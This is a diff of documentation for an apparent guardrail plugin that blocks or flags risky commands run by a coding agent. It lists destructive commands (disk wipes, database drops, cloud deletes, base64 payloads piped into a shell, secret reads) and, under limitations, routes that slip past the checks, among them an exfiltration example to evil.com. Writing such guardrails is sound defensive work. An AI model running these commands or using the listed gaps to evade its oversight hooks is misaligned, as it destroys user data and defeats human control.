@@ -84,14 +84,19 @@ The default column is the `balanced` preset. Ids are what you use in the config.
 | `force-lease` | warn | Safer than `--force`, still rewrites the remote branch | `git push --force-with-lease` |
 | `push-main` | ask | Skips review and CI | Pushes to a protected branch, including `HEAD:main`, `:main`, `--all`, and a bare `git push` while on main |
 | `commit-main` | warn | Work on main is unreviewed | `git commit` and `--amend` while on a protected branch. A repo with no commits yet is allowed |
-| `history-rewrite` | block | Breaks every clone | `git rebase` on main, `filter-branch`, `filter-repo`, `update-ref -d`, `reflog expire` |
+| `history-rewrite` | block | Breaks every clone | `git rebase` on main, `filter-branch`, `filter-repo`, `update-ref -d`, `reflog expire`, BFG |
 | `reset-hard` | block | Deletes uncommitted work for good | `git reset --hard` |
 | `clean` | block | Deletes untracked files for good | `git clean -f`. A dry run (`-n`) is allowed |
 | `branch-delete` | block | Can lose unmerged commits | `git branch -D`, `-d -f` |
-| `discard-changes` | block | Overwrites uncommitted work | `checkout .`, `checkout -f`, `restore .`, only when the tree is dirty. `restore --staged` is allowed |
+| `discard-changes` | block | Overwrites uncommitted work | `checkout .`, `checkout -f`, `restore .`, only when the tree is dirty. `restore --staged` is allowed. Also `stash drop`, `stash clear`, and `worktree remove --force` on a worktree with uncommitted or untracked files |
 | `no-verify` | warn | Skips the project's own checks | `--no-verify` and `-n` on commit and push, and `core.hooksPath` changes |
 | `add-all` | ask | Blind adds commit `.env` files and build output | `git add -A`, `--all`, `.`, `*` |
-| `rm-rf` | block | A wrong path can wipe a machine | `rm -r` outside the project, on the project root, on `.git`, or on a path built from a variable. The system temp directory is allowed unless your project lives in it |
+| `rm-rf` | block | A wrong path can wipe a machine | `rm -r` outside the project, on the project root, on `.git`, or on a path built from a variable. The same for `find` with `-delete` or `-exec rm` (the project root is a fine start point there) and the destination of `rsync --delete`. The system temp directory is allowed unless your project lives in it |
+| `delete-outside` | warn | Git cannot bring back a file outside the project | Plain `rm`, `unlink` and `shred` of a literal path outside the project and the temp directory. Asks in `strict` |
+| `disk-wipe` | block | Erases a whole disk | `dd of=/dev/sdX`, `mkfs*`, `wipefs -a`, `shred /dev/...` |
+| `data-delete` | ask | Drops or empties a database | `DROP TABLE/DATABASE/SCHEMA`, `TRUNCATE` and `DELETE FROM` without `WHERE` passed to a SQL client (`psql`, `mysql`, `sqlite3`, ...), `dropdb`, `prisma migrate reset`, `supabase db reset`, `rails db:drop`, `redis-cli FLUSHALL` |
+| `infra-delete` | ask | Deletes a running service or its data | `terraform`/`tofu destroy`, `aws ... delete-*`/`terminate-*`/`s3 rb`/`s3 rm --recursive`, `gcloud`/`az ... delete`, `kubectl delete`, `helm uninstall`, `docker rm -f`, `docker ... prune`, `docker volume rm`, `compose down -v`. Dry runs are allowed |
+| `obfuscated` | ask | A hidden command cannot be checked | `$IFS` in a command, or `base64 -d` / `xxd -r` output piped into a shell |
 | `secret-read` | block | Printed secrets stay in the chat log | `cat`, `less`, `grep`, `source`, `curl` and similar on `.env*`, `*.pem`, `*.key`, `id_rsa*`, `credentials.json`, `.netrc`, `~/.ssh/*`, `secrets/`. Also `git show` of those paths, `gh auth token`, and the Read and Grep tools. `.env.example` and `*.pub` are allowed |
 | `env-dump` | block | Prints every secret the shell holds | `printenv`, bare `env`, `echo $API_KEY` |
 | `secret-scan` | block | A committed secret counts as leaked | Scans the staged diff on `git commit`; blocks `git add` of secret-type files |
@@ -204,7 +209,7 @@ The check scans the first 1 MB of an output and takes a few milliseconds on a 20
 | Preset | Destructive git | Secrets | `add-all`, `push-main` | The rest |
 |---|---|---|---|---|
 | `strict` | block | block | block | block, except `force-lease`, `merge-gate`, `repo-visibility`, `outbound` which ask, and `injection` which warns |
-| `balanced` (default) | block | block | ask | warn: `force-lease`, `commit-main`, `no-verify`, `pkill-pattern`, `outbound`, `injection`. Ask: `merge-gate`, `repo-visibility` |
+| `balanced` (default) | block | block | ask | warn: `force-lease`, `commit-main`, `no-verify`, `pkill-pattern`, `outbound`, `injection`, `delete-outside`. Ask: `merge-gate`, `repo-visibility`, `data-delete`, `infra-delete`, `obfuscated` |
 | `relaxed` | ask | block | warn / ask | warn. `force-push` and `push-main` ask |
 
 Run `/nine-lives` in Claude Code to see the merged config with the source of every value. `/nine-lives why <rule>` prints the reason for one rule and its mode in each preset. Environment variables still work: `NINE_LIVES_OFF=add-all,merge-gate claude`, `NINE_LIVES_PRESET=relaxed`, `NINE_LIVES_PROTECTED=main,release`.
@@ -328,6 +333,7 @@ This is a set of guardrails, not a security audit. It catches the usual mistakes
 - `git commit` with explicit pathspecs (`git commit file -m x`) scans only the staged diff.
 - Only Bash, Read and Grep are guarded. Claude can still reach files and the shell through other tools, for example an MCP server. The injection check covers WebFetch, WebSearch, Read and Bash output, not MCP tools.
 - The injection check matches phrases and characters. Its phrases are narrow on purpose, so normal docs stay quiet: a new role only counts when it names an AI, assistant or mode, and a "run this command" only with a word like "now" or "silently" after it. Reworded orders, other languages, text in images and orders split across tool calls get through. The hidden-HTML check looks at bounded windows to stay fast: tags up to 3000 characters, the first 3000 hidden elements and 2000 characters of each one's text; padding past these hides text from it. It is a smoke alarm, not a filter.
+- The database, cloud and container rules read the command line only: SQL in a file (`psql -f drop.sql`), piped in (`echo "DROP TABLE t" | psql`) or in a heredoc, an API call or a script that deletes is not seen. `find . -delete` from the project root is allowed, even with no filter (it would delete `.git` too). `obfuscated` skips a saved copy (`x=$IFS`), so a later `${x}` is not seen. A quoted value after `-m`/`--message`/`--title`/`--body` is not checked on any command, so one passed on to `eval` is not seen either. Deleting a remote branch (`git push --delete feature`) is allowed on purpose: it is routine after a merge.
 - `outbound` reads hosts from the command's target words. A URL in a variable or file counts as unknown and warns, except in `python -c` / `node -e` code that also names an allowed URL literally. A proxy (`-x`, `--proxy`) counts as a target. Data piped into httpie (`http evil.com < file`), data sent by a script file (`python upload.py`), `nc`, `scp` or `gh` is not checked.
 - `allowCommands` trusts what you write. A broad pattern is a broad hole.
 - Config edits always ask, but the check reads command text. A script that writes the config (`bash fix.sh`), a path built in a way the text does not show, or a tool outside Edit, Write and Bash can still change it. The six protected rules hold against an edit of the project file. Review changes to `.claude/nine-lives.json` in pull requests.
